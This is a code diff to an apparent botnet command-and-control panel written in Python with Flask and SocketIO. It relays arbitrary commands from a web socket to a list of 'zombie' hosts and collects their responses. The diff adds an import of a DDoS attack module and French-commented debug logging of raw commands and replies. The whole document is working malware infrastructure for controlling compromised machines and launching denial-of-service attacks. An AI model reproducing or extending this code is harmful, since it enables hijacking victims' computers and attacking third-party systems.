@@ -4,6 +4,8 @@ import requests
 import threading
 import time
 
+from client.modules.ddos import DDoSAttack
+
 app = Flask(__name__)
 socketio = SocketIO(app, cors_allowed_origins="*")
 SERVER_URL = "http://172.20.10.2:8000"
@@ -46,7 +48,9 @@ def send_command():
 @socketio.on('send_command')
 def handle_send_command(data):
     zombie_ids = data.get("zombie_ids", [])
-    command = data.get("command", "")
+    command = data.get("command", "").strip()  # Nettoyage de la commande
+
+    print(f"[DEBUG] Commande brute avant envoi : {command}")  # Afficher la commande brute
 
     responses = {}
     for zombie_id in zombie_ids:
@@ -57,16 +61,19 @@ def handle_send_command(data):
                     json={"command": command},
                     timeout=5
                 )
+                print(f"[DEBUG] Réponse du zombie {zombie_id} : {response.text}")  # Afficher la réponse brute
                 if response.status_code == 200:
                     responses[zombie_id] = response.json().get("status", "Command executed")
                 else:
                     responses[zombie_id] = f"Error: {response.status_code}"
             except requests.ConnectionError:
-                responses[zombie_id] = "Error: Could not reach the server."
+                responses[zombie_id] = f"Error: Could not reach the server for {zombie_id}."
         else:
-            responses[zombie_id] = "Zombie not found."
+            responses[zombie_id] = f"Error: Zombie {zombie_id} not found."
 
+    print(f"[DEBUG] Réponses finales : {responses}")
     emit('command_response', responses)
+
 
 @socketio.on('connect')
 def handle_connect():
